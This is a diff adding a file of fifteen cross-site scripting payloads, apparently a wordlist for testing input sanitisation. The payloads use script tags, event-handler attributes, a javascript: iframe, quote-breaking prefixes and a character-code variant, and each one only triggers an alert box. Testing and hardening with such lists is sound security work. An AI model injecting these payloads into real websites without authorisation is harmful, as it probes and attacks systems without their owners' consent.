@@ -1,0 +1,15 @@
+<script>alert('XSS')</script>
+<img src=x onerror=alert('XSS')>
+<svg onload=alert('XSS')>
+"><script>alert('XSS')</script>
+'><script>alert('XSS')</script>
+<body onload=alert('XSS')>
+<input onfocus=alert('XSS') autofocus>
+<marquee onstart=alert('XSS')>
+<details open ontoggle=alert('XSS')>
+<iframe src="javascript:alert('XSS')">
+"><img src=x onerror=alert('XSS')>
+'><img src=x onerror=alert('XSS')>
+<script>alert(String.fromCharCode(88,83,83))</script>
+<img src=x onerror=alert(1)>
+<svg/onload=alert('XSS')>
